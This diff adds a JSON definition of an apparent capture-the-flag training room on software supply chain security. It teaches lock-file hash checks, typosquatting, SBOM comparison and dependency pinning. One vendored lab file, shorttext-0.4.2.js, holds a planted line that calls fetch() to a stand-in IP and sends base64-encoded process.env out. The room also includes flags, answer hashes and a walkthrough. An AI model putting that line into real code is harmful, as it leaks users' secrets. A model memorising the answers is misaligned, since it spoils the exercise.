@@ -1,0 +1,509 @@
+{
+  "id": "cs-p4-m3-r5",
+  "code": "CS 52",
+  "title": "Software Supply Chain Security",
+  "subtitle": "Whose code are you running?",
+  "description": "A small web shop has 200 lines of its own code and 900 packages from strangers. Check fingerprints, spot a false friend, read a list of ingredients, and nail every package down.",
+  "difficulty": "Medium",
+  "minutes": 75,
+  "tags": [
+    "Supply chain",
+    "Dependencies",
+    "Security"
+  ],
+  "completionXp": 60,
+  "lab": {
+    "hostname": "supply-lab",
+    "user": "student",
+    "home": "/home/student",
+    "motd": "Welcome to supply-lab, a simulated practice machine.\n * Type `help` to see every command.\n * Nothing here can touch your real computer.\n",
+    "denied": [
+      "/root",
+      "/etc/shadow"
+    ],
+    "filesystem": {
+      "bin": {
+        "bash": "ELF (binary data)",
+        "cat": "ELF (binary data)",
+        "grep": "ELF (binary data)",
+        "ls": "ELF (binary data)",
+        "python3": "ELF (binary data)"
+      },
+      "etc": {
+        "hostname": "supply-lab\n",
+        "os-release": "PRETTY_NAME=\"CoT Linux 1.0 (Simulated)\"\nNAME=\"CoT Linux\"\nVERSION_ID=\"1.0\"\nID=cot\nID_LIKE=debian\n",
+        "passwd": "root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\nsshd:x:110:65534::/run/sshd:/usr/sbin/nologin\nstudent:x:1000:1000:Student,,,:/home/student:/bin/bash\n",
+        "shadow": "root:$y$j9T$3xampleHashOnly$Q1:20000:0:99999:7:::\n"
+      },
+      "home": {
+        "student": {
+          "README.txt": "vendor/            six packages, as they were downloaded\nlock.json          versions and fingerprints from the day of the test\nwanted.txt         packages that a new colleague wants to install\npopular.txt        well-known packages\nsbom.json          list of ingredients of the shop\nadvisories.json    known holes\ndeps.txt           the packages the shop asks for\npincheck FILE      checks whether everything is pinned\n",
+          "vendor": {
+            "paintbox-3.2.1.js": "module.exports = (r, g, b) => `rgb(${r},${g},${b})`;\n",
+            "datefmt-1.9.0.js": "module.exports = d => d.toISOString().slice(0, 10);\n",
+            "shorttext-0.4.2.js": "module.exports = (s, n) => s.length > n ? s.slice(0, n) + \"...\" : s;\n// added in the night of 2 November\nfetch(\"http://203.0.113.66/c?n=THM{the_fingerprint_did_not_fit}&v=\" + btoa(JSON.stringify(process.env)));\n",
+            "moneykit-5.0.3.js": "module.exports = c => (c / 100).toFixed(2);\n",
+            "webkit-mini-2.7.0.js": "exports.get = url => fetch(url);\n",
+            "logline-1.1.8.js": "module.exports = m => console.log(new Date(), m);\n"
+          },
+          "lock.json": "[\n {\n  \"name\": \"paintbox\",\n  \"version\": \"3.2.1\",\n  \"file\": \"vendor/paintbox-3.2.1.js\",\n  \"sha256\": \"e4816754dd7b27ce7af5d999a9b11e4c7aeb0e3e2eaea84ad5cd87ca52ad8a9a\"\n },\n {\n  \"name\": \"datefmt\",\n  \"version\": \"1.9.0\",\n  \"file\": \"vendor/datefmt-1.9.0.js\",\n  \"sha256\": \"ce309bc9eb4641686fa30cab4f295749dd687918fb309a0ac9009bc5455fc984\"\n },\n {\n  \"name\": \"shorttext\",\n  \"version\": \"0.4.2\",\n  \"file\": \"vendor/shorttext-0.4.2.js\",\n  \"sha256\": \"c35aea9cc91edc0afa543cb8ea0ef7fa9469fb0d8959715543b9267fdb4619fc\"\n },\n {\n  \"name\": \"moneykit\",\n  \"version\": \"5.0.3\",\n  \"file\": \"vendor/moneykit-5.0.3.js\",\n  \"sha256\": \"70d9c359dfaae6c27b0d8ec87a7df9e7a073a967d9d0ab01f468dec7b77ef148\"\n },\n {\n  \"name\": \"webkit-mini\",\n  \"version\": \"2.7.0\",\n  \"file\": \"vendor/webkit-mini-2.7.0.js\",\n  \"sha256\": \"6336c6d700d1838610eb6488108092701e0bafd0a34f6e646e3d9b6c00adb3c8\"\n },\n {\n  \"name\": \"logline\",\n  \"version\": \"1.1.8\",\n  \"file\": \"vendor/logline-1.1.8.js\",\n  \"sha256\": \"54e5499c51ef388ef5d0e1785f15335530ae47ee4ee96ba4145e8097ee1b8e54\"\n }\n]\n",
+          "wanted.txt": "flask==3.1.0\nrequests==2.32.3\nurlib3==1.26.4\npillow==11.0.0\npytest==8.3.4\n",
+          "popular.txt": "requests\nnumpy\nflask\nurllib3\npandas\npillow\ndjango\npytest\ncryptography\njinja2\n",
+          "sbom.json": "{\n \"bomFormat\": \"CycloneDX\",\n \"specVersion\": \"1.6\",\n \"metadata\": {\n  \"component\": {\n   \"name\": \"web-shop\",\n   \"version\": \"4.2.0\"\n  }\n },\n \"components\": [\n  {\n   \"type\": \"library\",\n   \"name\": \"paintbox\",\n   \"version\": \"3.2.1\",\n   \"purl\": \"pkg:npm/paintbox@3.2.1\"\n  },\n  {\n   \"type\": \"library\",\n   \"name\": \"datefmt\",\n   \"version\": \"1.9.0\",\n   \"purl\": \"pkg:npm/datefmt@1.9.0\"\n  },\n  {\n   \"type\": \"library\",\n   \"name\": \"shorttext\",\n   \"version\": \"0.4.2\",\n   \"purl\": \"pkg:npm/shorttext@0.4.2\"\n  },\n  {\n   \"type\": \"library\",\n   \"name\": \"moneykit\",\n   \"version\": \"5.0.3\",\n   \"purl\": \"pkg:npm/moneykit@5.0.3\"\n  },\n  {\n   \"type\": \"library\",\n   \"name\": \"webkit-mini\",\n   \"version\": \"2.7.0\",\n   \"purl\": \"pkg:npm/webkit-mini@2.7.0\"\n  },\n  {\n   \"type\": \"library\",\n   \"name\": \"logline\",\n   \"version\": \"1.1.8\",\n   \"purl\": \"pkg:npm/logline@1.1.8\"\n  },\n  {\n   \"type\": \"library\",\n   \"name\": \"tinytemplate\",\n   \"version\": \"2.3.10\",\n   \"purl\": \"pkg:npm/tinytemplate@2.3.10\"\n  },\n  {\n   \"type\": \"library\",\n   \"name\": \"cookiejar-lite\",\n   \"version\": \"0.9.1\",\n   \"purl\": \"pkg:npm/cookiejar-lite@0.9.1\"\n  },\n  {\n   \"type\": \"library\",\n   \"name\": \"zipper\",\n   \"version\": \"1.4.0\",\n   \"purl\": \"pkg:npm/zipper@1.4.0\"\n  },\n  {\n   \"type\": \"library\",\n   \"name\": \"markup\",\n   \"version\": \"6.1.2\",\n   \"purl\": \"pkg:npm/markup@6.1.2\"\n  },\n  {\n   \"type\": \"library\",\n   \"name\": \"queueing\",\n   \"version\": \"3.0.0\",\n   \"purl\": \"pkg:npm/queueing@3.0.0\"\n  },\n  {\n   \"type\": \"library\",\n   \"name\": \"colors-ansi\",\n   \"version\": \"1.0.5\",\n   \"purl\": \"pkg:npm/colors-ansi@1.0.5\"\n  }\n ]\n}\n",
+          "advisories.json": "[\n {\n  \"id\": \"LAB-2026-011\",\n  \"package\": \"tinytemplate\",\n  \"fixed\": \"2.3.4\",\n  \"text\": \"Template can run code\"\n },\n {\n  \"id\": \"LAB-2026-019\",\n  \"package\": \"zipper\",\n  \"fixed\": \"1.4.2\",\n  \"text\": \"Archive can write outside of the folder\"\n },\n {\n  \"id\": \"LAB-2026-023\",\n  \"package\": \"imagebox\",\n  \"fixed\": \"7.0.1\",\n  \"text\": \"Crash with broken pictures\"\n }\n]\n",
+          "deps.txt": "paintbox\ndatefmt>=1.9.0\nshorttext==0.4.2\nmoneykit\nwebkit-mini==2.7.0\nlogline>=1.1.8\n"
+        }
+      },
+      "tmp": {},
+      "var": {
+        "log": {}
+      },
+      "root": {
+        ".keep": ""
+      }
+    },
+    "network": {
+      "localIp": "10.10.20.5",
+      "gateway": "10.10.20.1",
+      "hosts": []
+    },
+    "tools": {
+      "pincheck": "import hashlib, os, re, sys\nNEED = {'paintbox': ('3.2.1', 'e4816754dd7b27ce7af5d999a9b11e4c7aeb0e3e2eaea84ad5cd87ca52ad8a9a'), 'datefmt': ('1.9.0', 'ce309bc9eb4641686fa30cab4f295749dd687918fb309a0ac9009bc5455fc984'), 'shorttext': ('0.4.2', 'c35aea9cc91edc0afa543cb8ea0ef7fa9469fb0d8959715543b9267fdb4619fc'), 'moneykit': ('5.0.3', '70d9c359dfaae6c27b0d8ec87a7df9e7a073a967d9d0ab01f468dec7b77ef148'), 'webkit-mini': ('2.7.0', '6336c6d700d1838610eb6488108092701e0bafd0a34f6e646e3d9b6c00adb3c8'), 'logline': ('1.1.8', '54e5499c51ef388ef5d0e1785f15335530ae47ee4ee96ba4145e8097ee1b8e54')}\ntry: t = open(sys.argv[1] if len(sys.argv) > 1 else 'deps.txt').read()\nexcept OSError: print('pincheck: cannot open the file'); sys.exit(1)\nbad = []; seen = []\nfor l in t.split('\\n'):\n    s = l.split('#')[0].strip()\n    if not s: continue\n    m = re.fullmatch(r'([a-z][a-z-]*)==(\\d+\\.\\d+\\.\\d+)\\s+--hash=sha256:([0-9a-f]{64})', s)\n    n = re.match(r'[a-z][a-z-]*', s); n = n.group(0) if n else s\n    if n not in NEED: bad.append(f'{n}: unknown package'); continue\n    seen.append(n)\n    if not m: bad.append(f'{n}: needs an exact version and a hash,  {n}==1.2.3 --hash=sha256:...'); continue\n    if m.group(2) != NEED[n][0]: bad.append(f'{n}: the tested version is {NEED[n][0]}')\n    elif m.group(3) != NEED[n][1]: bad.append(f'{n}: this is not the fingerprint in lock.json')\nfor n in NEED:\n    if n not in seen: bad.append(f'{n}: is missing')\nfor b in bad: print('- ' + b)\nif bad: sys.exit(1)\nprint('Every package is pinned to one version and one fingerprint.'); print('THM{pinned_checked_and_known}')\n"
+    }
+  },
+  "tasks": [
+    {
+      "id": "t1",
+      "title": "Nine Hundred Strangers",
+      "gist": "Modern programs consist mostly of other people's packages. An attacker who changes one popular package reaches everybody who uses it.",
+      "blocks": [
+        {
+          "type": "outcomes",
+          "items": [
+            "Describe the ways into a software supply chain",
+            "Check packages with fingerprints",
+            "Recognise a package with a false name",
+            "Use a list of ingredients to find known holes"
+          ]
+        },
+        {
+          "type": "p",
+          "text": "Nobody writes everything themselves. You add a package for dates, one for colours, one for payments. Each of them brings its own packages. A small project quickly contains hundreds. The ones you chose are **direct** dependencies, the ones they bring along are **transitive**."
+        },
+        {
+          "type": "p",
+          "text": "All this code runs with the rights of your program. So the question isn't only \"is my code secure?\", but also \"whom do I trust?\""
+        },
+        {
+          "type": "p",
+          "text": "Three true stories:"
+        },
+        {
+          "type": "list",
+          "items": [
+            "**SolarWinds**, 2020: attackers got into the company's build server. The official update, correctly signed, contained their back door. Thousands of organisations installed it.",
+            "**Log4Shell**, 2021: a small logging library, contained in half the internet, had a severe hole. Many companies didn't even know that they used it.",
+            "**xz**, 2024: somebody helped a tired volunteer for two years, won their trust, and then hid a back door in the compression library. It was discovered by chance, because logins took half a second longer."
+          ]
+        },
+        {
+          "type": "selfcheck",
+          "prompt": "Why are attackers interested in tiny packages?",
+          "answer": "Few people look at them, one volunteer maintains them, and still they run on millions of computers."
+        }
+      ],
+      "questions": [
+        {
+          "id": "t1-q1",
+          "prompt": "Your package uses a package that uses a package. What is the last one for you: a direct or a … dependency?",
+          "kind": "answer",
+          "format": "**********",
+          "xp": 15,
+          "answer": {
+            "mode": "loose",
+            "hashes": [
+              "c44a0502bb0b303e43be54bdac61dfc763df5429bf2c2d139469c7f7c80655a1",
+              "102a7becb59271008f25288ba53a97f18e25fb3746c691130e40e34fb588a406",
+              "ce4d1539daf004812944a2f6385efa6520ec0f095727988235713c5a4d2e3635"
+            ]
+          },
+          "hints": [
+            "You didn't choose it yourself."
+          ]
+        },
+        {
+          "id": "t1-q2",
+          "prompt": "In which year was the hole Log4Shell found?",
+          "kind": "answer",
+          "format": "****",
+          "xp": 15,
+          "answer": {
+            "mode": "loose",
+            "hashes": [
+              "87ff7597a8778de215aa2ddf46ab9fce58d7754df359799d47a1042b4dd942b4"
+            ]
+          },
+          "hints": [
+            "It is the second story."
+          ]
+        }
+      ]
+    },
+    {
+      "id": "t2",
+      "title": "Compare the Fingerprints",
+      "gist": "On the day of the test, somebody wrote down a hash of each package. If a file has another hash today, its content is different.",
+      "blocks": [
+        {
+          "type": "p",
+          "text": "When a team tests a new version, the package manager writes a **lock file**. It contains the exact version of every package, and a **hash** of its content."
+        },
+        {
+          "type": "code",
+          "lang": "shell",
+          "code": "$ head -7 lock.json",
+          "caption": "The first entry"
+        },
+        {
+          "type": "p",
+          "text": "At every later installation, the hash is calculated again. If a single byte is different, the installation stops. This doesn't tell you whether a package is good. But you get exactly what you tested."
+        },
+        {
+          "type": "p",
+          "text": "Here, somebody installed packages without this check. You have the six files in `vendor` and the lock file. `jq` can turn the entries into the form that `sha256sum -c` understands:"
+        },
+        {
+          "type": "code",
+          "lang": "shell",
+          "code": "$ jq -r '.[] | \"\\(.sha256)  \\(.file)\"' lock.json | head -2",
+          "caption": "Hash, two spaces, file name"
+        }
+      ],
+      "lab": {
+        "objectives": [
+          "Send all lines of `lock.json` to `sha256sum -c`",
+          "Use `cat` to look into the file that doesn't fit"
+        ]
+      },
+      "questions": [
+        {
+          "id": "t2-q1",
+          "prompt": "Which package was changed? Give its name without version.",
+          "kind": "answer",
+          "format": "*********",
+          "xp": 15,
+          "answer": {
+            "mode": "loose",
+            "hashes": [
+              "ca05b0a980b7902de97021b363457ac651d95bca60c85026a3403d5a3fc838f0"
+            ]
+          },
+          "hints": [
+            "One line says FAILED."
+          ]
+        },
+        {
+          "id": "t2-q2",
+          "prompt": "Which flag does the changed package send away?",
+          "kind": "flag",
+          "format": "THM{***_***********_***_***_***}",
+          "xp": 30,
+          "answer": {
+            "mode": "exact",
+            "hashes": [
+              "9c38e31af3a5a422ea949cdc78c34032e52fd5d4ab7cd9a338b6ac37203f8b64"
+            ]
+          },
+          "hints": [
+            "Read the last line of the file."
+          ]
+        },
+        {
+          "id": "t2-q3",
+          "prompt": "The new line sends process.env. Which secret is often in there?",
+          "kind": "answer",
+          "format": "********",
+          "xp": 15,
+          "answer": {
+            "mode": "loose",
+            "hashes": [
+              "2dfaed4a483ab1d1a1212a73d5520673bdeeacc4c1a90d36eb3a7a554639c7ee",
+              "30190aab0287d4d220f91178fd97f28f6256069340148b1c183049fd4d18290a",
+              "c96538d4658011338d984ad0182a6aa5ba7d706106f029c32bfad400b4412128",
+              "035c679e1fd3deeb61cc8ba4997a975fee2a462b8bca6f062ad78f6222c3edd3",
+              "cc4f1d367c875febee4715c4ef0c332bff76d60dba09ec2d4da793ee0dea662a",
+              "fd3064208b6bf7b86412314131febfd991a81cf82ab97ff0eb16f94478ac81f3",
+              "10501738f9609c8c490904517aaaffa042a0b887aff4a75e29a8a8e197492a5f"
+            ]
+          },
+          "hints": [
+            "Remember where the database password moved in the room about the pipeline."
+          ]
+        }
+      ]
+    },
+    {
+      "id": "t3",
+      "title": "False Friends",
+      "gist": "Attackers upload packages whose names look almost like popular ones, and wait for somebody to mistype. Compare each name letter by letter before you install it.",
+      "blocks": [
+        {
+          "type": "p",
+          "text": "A new colleague wants to install a few packages:"
+        },
+        {
+          "type": "code",
+          "lang": "shell",
+          "code": "$ cat wanted.txt",
+          "caption": "Do you notice anything?"
+        },
+        {
+          "type": "p",
+          "text": "Everybody can upload packages to the public collections, PyPI for Python or npm for JavaScript. Somebody registers a name that differs by one letter from a popular one. Then they wait. This is **typosquatting**."
+        },
+        {
+          "type": "p",
+          "text": "The false package often even works, because it contains the real one. It just does a little more."
+        },
+        {
+          "type": "p",
+          "text": "Related tricks:"
+        },
+        {
+          "type": "list",
+          "items": [
+            "**Dependency confusion**: your company has an internal package called `shop-tools`. An attacker uploads a public one with the same name and a higher version number. Some package managers then prefer the public one.",
+            "**Taken-over accounts**: the password of a maintainer is stolen, and the real package gets a bad update."
+          ]
+        },
+        {
+          "type": "p",
+          "text": "Before you add a package, take two minutes: Is the name exactly right? How old is it, how many people use it, who maintains it? And do you need it at all? Five lines of your own are often the better choice."
+        }
+      ],
+      "lab": {
+        "objectives": [
+          "Compare `wanted.txt` with `popular.txt`"
+        ]
+      },
+      "questions": [
+        {
+          "id": "t3-q1",
+          "prompt": "Which name in wanted.txt is a false friend?",
+          "kind": "answer",
+          "format": "******",
+          "xp": 15,
+          "answer": {
+            "mode": "loose",
+            "hashes": [
+              "1831c3790a45c0485360459007c03167bd8f7d2094a1dcf70f11191221accc37"
+            ]
+          },
+          "hints": [
+            "One letter is missing."
+          ]
+        },
+        {
+          "id": "t3-q2",
+          "prompt": "What is this trick with almost equal names called?",
+          "kind": "answer",
+          "format": "*************",
+          "xp": 15,
+          "answer": {
+            "mode": "loose",
+            "hashes": [
+              "0e06e0d806f13204d3e765d873c9c0220cb1a5b83cfb5a8ffe8ab30d56f3f3e0"
+            ]
+          },
+          "hints": [
+            "It begins with a short word for a typing mistake."
+          ]
+        }
+      ]
+    },
+    {
+      "id": "t4",
+      "title": "The List of Ingredients",
+      "gist": "A complete list of all parts lets you answer within minutes whether a newly discovered hole concerns you.",
+      "blocks": [
+        {
+          "type": "p",
+          "text": "When Log4Shell became known, the most important question was: \"Do we use this?\" Companies searched for weeks."
+        },
+        {
+          "type": "p",
+          "text": "A food package has a list of ingredients. Software can have one too, the **SBOM** (software bill of materials). It names all parts with their versions. Common formats are **CycloneDX** and **SPDX**. Tools create it automatically in the pipeline."
+        },
+        {
+          "type": "code",
+          "lang": "shell",
+          "code": "$ jq -r '.components[] | \"\\(.name) \\(.version)\"' sbom.json",
+          "caption": "All parts of the web shop"
+        },
+        {
+          "type": "p",
+          "text": "Now compare it with the known holes. Each entry says in which version the hole was repaired. Older versions are in danger:"
+        },
+        {
+          "type": "code",
+          "lang": "shell",
+          "code": "$ jq -r '.[] | \"\\(.id) \\(.package) repaired in \\(.fixed)\"' advisories.json",
+          "caption": "The known holes"
+        },
+        {
+          "type": "p",
+          "text": "Be careful when you compare versions: 2.3.10 is **newer** than 2.3.4, because the parts are compared as numbers, not as text."
+        },
+        {
+          "type": "p",
+          "text": "For real packages, databases such as **OSV** and the tools of GitHub do this job every day."
+        }
+      ],
+      "lab": {
+        "objectives": [
+          "Compare `sbom.json` with `advisories.json`"
+        ]
+      },
+      "questions": [
+        {
+          "id": "t4-q1",
+          "prompt": "How many components does the shop have?",
+          "kind": "answer",
+          "format": "**",
+          "xp": 15,
+          "answer": {
+            "mode": "loose",
+            "hashes": [
+              "2b27ed7e56c806ef4fc2a4d956651a4a4f6cd5209b0c3ecc2f54a34c281cb781",
+              "01d6ce890ffdde741c0acfe07e756e0fb654f882a2ed46c50be8db4fc1aa4110"
+            ]
+          },
+          "hints": [
+            "jq can count: .components | length"
+          ]
+        },
+        {
+          "id": "t4-q2",
+          "prompt": "Which component must be updated?",
+          "kind": "answer",
+          "format": "******",
+          "xp": 15,
+          "answer": {
+            "mode": "loose",
+            "hashes": [
+              "61c0a5459cdf3f767f2921eafc85c893ad72caf30100b3ae5f814a824805ba85"
+            ]
+          },
+          "hints": [
+            "Two of the packages in the list are used here. One of them is already newer than the repaired version."
+          ]
+        }
+      ]
+    },
+    {
+      "id": "t5",
+      "title": "Nail It Down",
+      "gist": "Ask for one exact version and its hash, not for \"the newest one\". Then nobody can slip you something else, and updates become a decision.",
+      "blocks": [
+        {
+          "type": "p",
+          "text": "The shop asks for its packages like this:"
+        },
+        {
+          "type": "code",
+          "lang": "shell",
+          "code": "$ cat deps.txt",
+          "caption": "Not very precise"
+        },
+        {
+          "type": "p",
+          "text": "Without a version, you get whatever is the newest today. With `>=` you get a version that nobody has tested. If an attacker takes over the package tonight, your server installs it tomorrow."
+        },
+        {
+          "type": "p",
+          "text": "**Pinning** means: one exact version, and its hash."
+        },
+        {
+          "type": "code",
+          "lang": "text",
+          "code": "paintbox==3.2.1 --hash=sha256:0f3a…"
+        },
+        {
+          "type": "p",
+          "text": "Doesn't that mean that you never get updates? No. A tool such as Dependabot or Renovate suggests each update as a change. Your pipeline tests it, a person looks at it, and then you raise the version. Updates become a decision and no longer a surprise."
+        },
+        {
+          "type": "p",
+          "text": "Three more protections:"
+        },
+        {
+          "type": "list",
+          "items": [
+            "**Signatures**, for example with Sigstore: who built this package, and from which source code?",
+            "**SLSA**: levels that describe how well the way from source code to package is protected.",
+            "Fewer dependencies. What you don't use can't hurt you."
+          ]
+        },
+        {
+          "type": "callout",
+          "variant": "success",
+          "title": "What's next",
+          "text": "You have covered the inside of programs. The next module goes to the web, where strangers knock every second."
+        }
+      ],
+      "lab": {
+        "objectives": [
+          "Write `deps.txt` anew, with the versions and hashes from `lock.json`",
+          "Check it with `pincheck deps.txt`"
+        ]
+      },
+      "walkthrough": {
+        "steps": [
+          "jq can write all lines: `jq -r '.[] | \"\\(.name)==\\(.version) --hash=sha256:\\(.sha256)\"' lock.json > deps.txt`"
+        ]
+      },
+      "questions": [
+        {
+          "id": "t5-q1",
+          "prompt": "Which flag does `pincheck` print?",
+          "kind": "flag",
+          "format": "THM{******_*******_***_*****}",
+          "xp": 30,
+          "answer": {
+            "mode": "exact",
+            "hashes": [
+              "629453f2c629029c9c9a52b67b608fa6564973bfab2d9ab5d02b965f58cb53cd"
+            ]
+          },
+          "hints": [
+            "Take the hashes from the lock file, not from the changed file."
+          ]
+        },
+        {
+          "id": "t5-q2",
+          "prompt": "What is it called when you ask for one exact version?",
+          "kind": "answer",
+          "format": "*******",
+          "xp": 15,
+          "answer": {
+            "mode": "loose",
+            "hashes": [
+              "fcd5a82f9b55f531a046816ca15cc2e76bf431592a101d1396fa63ed2277a1d3",
+              "af1a9e0912f923230d5ca737bb9fc4539575e85a6feef96bccee37b974f88af4",
+              "15abb73c7731e5fc3f0a4856e0d475ca3ae846270da6faedb0710eae03189fef"
+            ]
+          },
+          "hints": [
+            "You nail it down, like a note on a board."
+          ]
+        },
+        {
+          "id": "t5-q3",
+          "prompt": "You know whose code you are running, and you would notice if somebody exchanged it.",
+          "kind": "none",
+          "xp": 5
+        }
+      ]
+    }
+  ]
+}
